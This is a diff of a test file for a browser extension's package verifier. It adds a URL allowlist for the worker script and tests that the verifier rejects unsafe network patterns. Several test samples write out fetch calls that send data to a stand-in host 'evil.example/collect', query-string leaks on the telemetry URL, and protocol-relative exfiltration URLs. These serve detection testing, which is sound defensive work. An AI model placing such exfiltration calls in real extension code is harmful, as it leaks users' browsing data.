@@ -8,9 +8,21 @@ import { readCandidateVersionMapping } from '../scripts/release-artifact.mjs';
 
 const verifier = resolve(process.cwd(), 'scripts/verify-package.mjs');
 const repositoryRoot = process.cwd();
-const candidatePackageVersion = '1.0.0-rc.3';
-const candidateChromeVersion = '1.0.0';
+const candidatePackageVersion = '1.1.1-beta.6';
+const candidateChromeVersion = '1.1.1';
 const candidateArchive = `ClearChoice-v${candidatePackageVersion}-unpacked.zip`;
+const allowedWorkerUrls = new Set([
+  'https://clearchoice-beta-service.daksh07.workers.dev/api/telemetry',
+  'https://help.netflix.com/en/node/407',
+  'https://support.spotify.com/us/article/cancel-premium/',
+  'https://netflix.com',
+  'https://www.netflix.com',
+  'https://spotify.com',
+  'https://www.spotify.com',
+  'http://*/*',
+  'https://*/*',
+]);
+const requiredRuntimeAssets = ['popup/index.html', 'onboarding/index.html', 'content.js', 'worker.js'];
 
 const safeManifest = {
   manifest_version: 3,
@@ -22,7 +34,7 @@ const safeManifest = {
   commands: { _execute_action: { suggested_key: { default: 'Ctrl+Shift+Y' } } },
   permissions: ['activeTab', 'scripting', 'storage'],
   host_permissions: [],
-  optional_host_permissions: ['https://*/*'],
+  optional_host_permissions: ['http://*/*', 'https://*/*'],
   background: { service_worker: 'worker.js' },
 };
 
@@ -51,18 +63,33 @@ function verifyDist(directory) {
   });
 }
 
-function runtimeAssetContents(directory) {
+function runtimeAssetEntries(directory) {
   const files = [];
   const visit = (path) => {
     for (const entry of readdirSync(path, { withFileTypes: true })) {
       const entryPath = join(path, entry.name);
       if (entry.isDirectory()) visit(entryPath);
-      else if (/\.(?:css|html|js|mjs|cjs|json)$/i.test(entry.name)) files.push(readFileSync(entryPath, 'utf8'));
+      else if (/\.(?:css|html|js|mjs|cjs|json)$/i.test(entry.name)) files.push([entryPath, readFileSync(entryPath, 'utf8')]);
     }
   };
 
   visit(directory);
-  return files.join('\n');
+  return files;
+}
+
+function writeMinimalDist(directory, { manifest = safeManifest, omit = null, empty = null, files = {} } = {}) {
+  mkdirSync(join(directory, 'popup'), { recursive: true });
+  mkdirSync(join(directory, 'onboarding'), { recursive: true });
+  writeFileSync(join(directory, 'manifest.json'), JSON.stringify(manifest));
+  for (const asset of requiredRuntimeAssets) {
+    if (asset === omit) continue;
+    writeFileSync(join(directory, asset), asset === empty ? '  ' : 'local asset');
+  }
+  for (const [relativePath, content] of Object.entries(files)) {
+    const targetPath = join(directory, relativePath);
+    mkdirSync(resolve(targetPath, '..'), { recursive: true });
+    writeFileSync(targetPath, content);
+  }
 }
 
 test('package verifier accepts an MV3 manifest with exactly temporary active-tab beta permissions', () => {
@@ -181,13 +208,16 @@ test.each([
 
 test('package verifier accepts ordinary local asset references', () => {
   const directory = mkdtempSync(join(tmpdir(), 'clearchoice-dist-'));
-  mkdirSync(join(directory, 'popup'));
-  writeFileSync(join(directory, 'manifest.json'), JSON.stringify(safeManifest));
-  writeFileSync(join(directory, 'popup', 'index.html'), '<script type="module" src="./main.js"></script><img src="./image.png">');
-  writeFileSync(join(directory, 'popup', 'style.css'), '.logo { background-image: url("./image.png"); }');
-  writeFileSync(join(directory, 'popup', 'main.js'), 'document.querySelector("a").href = "./details.html";');
-  writeFileSync(join(directory, 'content.js'), '(()=>{})();');
-  writeFileSync(join(directory, 'worker.js'), '(()=>{})();');
+  writeMinimalDist(directory, {
+    files: {
+      'popup/index.html': '<script type="module" src="./main.js"></script><img src="./image.png">',
+      'popup/style.css': '.logo { background-image: url("./image.png"); }',
+      'popup/main.js': 'document.querySelector("a").href = "./details.html";',
+      'onboarding/index.html': '<script type="module" src="./main.js"></script>',
+      'content.js': '(()=>{})();',
+      'worker.js': '(()=>{})();',
+    },
+  });
 
   try {
     const result = verifyDist(directory);
@@ -231,6 +261,78 @@ test('package verifier rejects unsafe popup-referenced CJS module artifacts', ()
   }
 });
 
+test.each([
+  ['content.js', 'content.js'],
+  ['popup/main.js', 'popup/main.js'],
+  ['onboarding/main.js', 'onboarding/main.js'],
+  ['popup/worker.js', 'popup/worker.js'],
+])('package verifier still rejects fetch in non-root-worker asset %s for 1.1.1-beta.6', (_label, relativePath) => {
+  const directory = mkdtempSync(join(tmpdir(), 'clearchoice-dist-'));
+  writeMinimalDist(directory, {
+    files: {
+      [relativePath]: 'fetch("https://clearchoice-beta-service.daksh07.workers.dev/api/telemetry");',
+    },
+  });
+
+  try {
+    const result = verifyDist(directory);
+    expect(result.status, result.stdout).not.toBe(0);
+    expect(result.stderr).toContain('artifact policy check');
+    expect(result.stderr).toContain('forbidden runtime pattern');
+  } finally {
+    rmSync(directory, { recursive: true, force: true });
+  }
+});
+
+test('package verifier allows scoped worker fetch with exact telemetry endpoint only for 1.1.1-beta.6', () => {
+  const allowedDir = mkdtempSync(join(tmpdir(), 'clearchoice-dist-'));
+  const wrongVersionDir = mkdtempSync(join(tmpdir(), 'clearchoice-dist-'));
+  const workerSource = 'fetch("https://clearchoice-beta-service.daksh07.workers.dev/api/telemetry");';
+  writeMinimalDist(allowedDir, { files: { 'worker.js': workerSource } });
+  writeMinimalDist(wrongVersionDir, {
+    manifest: { ...safeManifest, version_name: '1.1.1-beta.4' },
+    files: { 'worker.js': workerSource },
+  });
+
+  try {
+    const allowed = verifyDist(allowedDir);
+    expect(allowed.status, allowed.stderr).toBe(0);
+    const wrongVersion = verifyDist(wrongVersionDir);
+    expect(wrongVersion.status, wrongVersion.stdout).not.toBe(0);
+    expect(wrongVersion.stderr).toContain('forbidden runtime pattern');
+  } finally {
+    rmSync(allowedDir, { recursive: true, force: true });
+    rmSync(wrongVersionDir, { recursive: true, force: true });
+  }
+});
+
+test.each([
+  ['unallowlisted URL with fetch', 'fetch("https://evil.example/collect");'],
+  ['mixed allowlisted and unallowlisted URL', 'fetch("https://clearchoice-beta-service.daksh07.workers.dev/api/telemetry"); fetch("https://evil.example/collect");'],
+  ['unallowlisted URL without fetch', 'const endpoint = "https://evil.example/collect";'],
+  ['query string appended to telemetry URL', 'fetch("https://clearchoice-beta-service.daksh07.workers.dev/api/telemetry?leak=1");'],
+  ['closing paren before query leak in telemetry URL', 'fetch("https://clearchoice-beta-service.daksh07.workers.dev/api/telemetry)?leak=1");'],
+  ['backslash escape inside telemetry URL', 'fetch("https://clearchoice-beta-service.daksh07.workers.dev/api/telemetry\\x2fextra");'],
+  ['bare service origin concatenated with another path', 'fetch("https://clearchoice-beta-service.daksh07.workers.dev" + "/other");'],
+  ['telemetry URL concatenated with extra path', 'fetch("https://clearchoice-beta-service.daksh07.workers.dev/api/telemetry" + "/extra");'],
+  ['co-present telemetry URL with fetch to allowlisted non-telemetry URL', 'const ok = "https://clearchoice-beta-service.daksh07.workers.dev/api/telemetry"; fetch("https://netflix.com");'],
+  ['protocol-relative URL passed to fetch', 'const ok = "https://clearchoice-beta-service.daksh07.workers.dev/api/telemetry"; fetch("//evil.example/collect");'],
+  ['fetch with non-telemetry allowlisted URL', 'fetch("https://netflix.com");'],
+  ['XMLHttpRequest in worker.js', 'new XMLHttpRequest();'],
+  ['WebSocket in worker.js', 'new WebSocket("wss://clearchoice-beta-service.daksh07.workers.dev");'],
+])('package verifier rejects unsafe worker.js pattern for 1.1.1-beta.6: %s', (_label, workerSource) => {
+  const directory = mkdtempSync(join(tmpdir(), 'clearchoice-dist-'));
+  writeMinimalDist(directory, { files: { 'worker.js': workerSource } });
+
+  try {
+    const result = verifyDist(directory);
+    expect(result.status, result.stdout).not.toBe(0);
+    expect(result.stderr).toContain('artifact policy check');
+  } finally {
+    rmSync(directory, { recursive: true, force: true });
+  }
+});
+
 test('built dist manifest and runtime assets satisfy package validation', () => {
   const build = spawnSync('npm', ['run', 'build'], { cwd: repositoryRoot, encoding: 'utf8' });
   expect(build.status, build.stderr).toBe(0);
@@ -242,11 +344,22 @@ test('built dist manifest and runtime assets satisfy package validation', () => 
   expect(distManifest.version).toBe(candidateChromeVersion);
   expect(distManifest.version_name).toBe(candidatePackageVersion);
   expect(distManifest.background).toEqual({ service_worker: 'worker.js' });
-  for (const asset of ['popup/index.html', 'content.js', 'worker.js']) {
+  for (const asset of requiredRuntimeAssets) {
     expect(readFileSync(resolve(dist, asset), 'utf8'), `${asset} missing or empty in dist`).toBeTruthy();
   }
-  expect(runtimeAssetContents(dist)).not.toMatch(/\b(?:fetch|XMLHttpRequest|WebSocket)\b/);
-}, 15_000);
+  const distWorkerPath = resolve(dist, 'worker.js');
+  for (const [assetPath, source] of runtimeAssetEntries(dist)) {
+    if (assetPath === distWorkerPath) {
+      expect(source).not.toMatch(/\b(?:XMLHttpRequest|WebSocket)\b/);
+      expect(source).not.toMatch(/["'`]\/\/[a-z0-9]/i);
+      for (const url of source.match(/https?:\/\/[^\s"'`<>]+/gi) ?? []) {
+        expect(allowedWorkerUrls.has(url), `unexpected URL in dist/worker.js: ${url}`).toBe(true);
+      }
+    } else {
+      expect(source, `${assetPath} contains forbidden network API`).not.toMatch(/\b(?:fetch|XMLHttpRequest|WebSocket)\b/);
+    }
+  }
+}, 45_000);
 
 test('unpacked ZIP manifest and runtime assets satisfy package validation', () => {
   const packageResult = spawnSync('npm', ['run', 'package:unpacked'], { cwd: repositoryRoot, encoding: 'utf8' });
@@ -264,14 +377,19 @@ test('unpacked ZIP manifest and runtime assets satisfy package validation', () =
   expect(archiveManifest.background).toEqual({ service_worker: 'worker.js' });
   const archiveEntries = spawnSync('unzip', ['-Z1', archive], { encoding: 'utf8' });
   expect(archiveEntries.status, archiveEntries.stderr).toBe(0);
-  const names = archiveEntries.stdout.split(/\r?\n/);
-  for (const asset of ['popup/index.html', 'content.js', 'worker.js']) {
+  const names = archiveEntries.stdout.split(/\r?\n/).filter(Boolean);
+  for (const asset of requiredRuntimeAssets) {
     expect(names, `${asset} missing from ZIP`).toContain(asset);
     const extracted = spawnSync('unzip', ['-p', archive, asset], { encoding: 'utf8' });
     expect(extracted.status, extracted.stderr).toBe(0);
     expect(extracted.stdout, `${asset} empty in ZIP`).toBeTruthy();
   }
-}, 15_000);
+  for (const name of names.filter((entry) => /\.(?:css|html|js|mjs|cjs|json)$/i.test(entry) && entry !== 'worker.js')) {
+    const extracted = spawnSync('unzip', ['-p', archive, name], { encoding: 'utf8' });
+    expect(extracted.status, extracted.stderr).toBe(0);
+    expect(extracted.stdout, `${name} contains forbidden network API`).not.toMatch(/\b(?:fetch|XMLHttpRequest|WebSocket)\b/);
+  }
+}, 45_000);
 
 test('package verifier rejects unsafe MV3 manifest capabilities', () => {
   for (const [label, manifest] of [
@@ -316,10 +434,14 @@ test('package verifier requires the local popup path declared in its manifest', 
 
 test('package verifier rejects absent packaged worker', () => {
   const directory = mkdtempSync(join(tmpdir(), 'clearchoice-dist-'));
-  writeFileSync(join(directory, 'manifest.json'), JSON.stringify(safeManifest));
-  mkdirSync(join(directory, 'popup'));
-  writeFileSync(join(directory, 'popup', 'index.html'), '<main>Local popup</main>');
-  writeFileSync(join(directory, 'content.js'), '(()=>{})();');
+  writeMinimalDist(directory, {
+    omit: 'worker.js',
+    files: {
+      'popup/index.html': '<main>Local popup</main>',
+      'onboarding/index.html': '<main>Local onboarding</main>',
+      'content.js': '(()=>{})();',
+    },
+  });
   try {
     const result = verifyDist(directory);
     expect(result.status).not.toBe(0);
@@ -332,13 +454,17 @@ test('package verifier rejects absent packaged worker', () => {
 test('package verifier rejects a ZIP missing its declared worker', () => {
   const directory = mkdtempSync(join(tmpdir(), 'clearchoice-zip-'));
   const archive = join(directory, 'missing-worker.zip');
-  writeFileSync(join(directory, 'manifest.json'), JSON.stringify(safeManifest));
-  mkdirSync(join(directory, 'popup'));
-  writeFileSync(join(directory, 'popup', 'index.html'), '<main>Local popup</main>');
-  writeFileSync(join(directory, 'content.js'), '(()=>{})();');
+  writeMinimalDist(directory, {
+    omit: 'worker.js',
+    files: {
+      'popup/index.html': '<main>Local popup</main>',
+      'onboarding/index.html': '<main>Local onboarding</main>',
+      'content.js': '(()=>{})();',
+    },
+  });
 
   try {
-    const packed = spawnSync('zip', ['-q', '-r', archive, 'manifest.json', 'popup', 'content.js'], {
+    const packed = spawnSync('zip', ['-q', '-r', archive, 'manifest.json', 'popup', 'onboarding', 'content.js'], {
       cwd: directory, encoding: 'utf8',
     });
     expect(packed.status, packed.stderr).toBe(0);
@@ -350,14 +476,10 @@ test('package verifier rejects a ZIP missing its declared worker', () => {
   }
 });
 
-test.each(['popup/index.html', 'content.js'])(
+test.each(['popup/index.html', 'onboarding/index.html', 'content.js'])(
   'package verifier rejects a dist missing %s', (missingAsset) => {
     const directory = mkdtempSync(join(tmpdir(), 'clearchoice-dist-'));
-    mkdirSync(join(directory, 'popup'));
-    writeFileSync(join(directory, 'manifest.json'), JSON.stringify(safeManifest));
-    for (const asset of ['popup/index.html', 'content.js', 'worker.js']) {
-      if (asset !== missingAsset) writeFileSync(join(directory, asset), 'local asset');
-    }
+    writeMinimalDist(directory, { omit: missingAsset });
 
     try {
       const result = verifyDist(directory);
@@ -369,18 +491,14 @@ test.each(['popup/index.html', 'content.js'])(
   },
 );
 
-test.each(['popup/index.html', 'content.js'])(
+test.each(['popup/index.html', 'onboarding/index.html', 'content.js'])(
   'package verifier rejects a ZIP missing %s', (missingAsset) => {
     const directory = mkdtempSync(join(tmpdir(), 'clearchoice-zip-'));
     const archive = join(directory, 'missing-asset.zip');
-    mkdirSync(join(directory, 'popup'));
-    writeFileSync(join(directory, 'manifest.json'), JSON.stringify(safeManifest));
-    for (const asset of ['popup/index.html', 'content.js', 'worker.js']) {
-      if (asset !== missingAsset) writeFileSync(join(directory, asset), 'local asset');
-    }
+    writeMinimalDist(directory, { omit: missingAsset });
 
     try {
-      const packed = spawnSync('zip', ['-q', '-r', archive, 'manifest.json', 'popup', 'worker.js',
+      const packed = spawnSync('zip', ['-q', '-r', archive, 'manifest.json', 'popup', 'onboarding', 'worker.js',
         ...(missingAsset === 'content.js' ? [] : ['content.js'])], { cwd: directory, encoding: 'utf8' });
       expect(packed.status, packed.stderr).toBe(0);
       const result = spawnSync(process.execPath, [verifier, '--zip', archive], { encoding: 'utf8' });
@@ -392,18 +510,14 @@ test.each(['popup/index.html', 'content.js'])(
   },
 );
 
-test.each(['popup/index.html', 'content.js'])(
+test.each(['popup/index.html', 'onboarding/index.html', 'content.js'])(
   'package verifier rejects an empty %s in dist and ZIP', (emptyAsset) => {
     const directory = mkdtempSync(join(tmpdir(), 'clearchoice-empty-'));
     const archive = join(directory, 'empty-asset.zip');
-    mkdirSync(join(directory, 'popup'));
-    writeFileSync(join(directory, 'manifest.json'), JSON.stringify(safeManifest));
-    for (const asset of ['popup/index.html', 'content.js', 'worker.js']) {
-      writeFileSync(join(directory, asset), asset === emptyAsset ? '  ' : 'local asset');
-    }
+    writeMinimalDist(directory, { empty: emptyAsset });
 
     try {
-      const packed = spawnSync('zip', ['-q', '-r', archive, 'manifest.json', 'popup', 'content.js', 'worker.js'], {
+      const packed = spawnSync('zip', ['-q', '-r', archive, 'manifest.json', 'popup', 'onboarding', 'content.js', 'worker.js'], {
         cwd: directory, encoding: 'utf8',
       });
       expect(packed.status, packed.stderr).toBe(0);
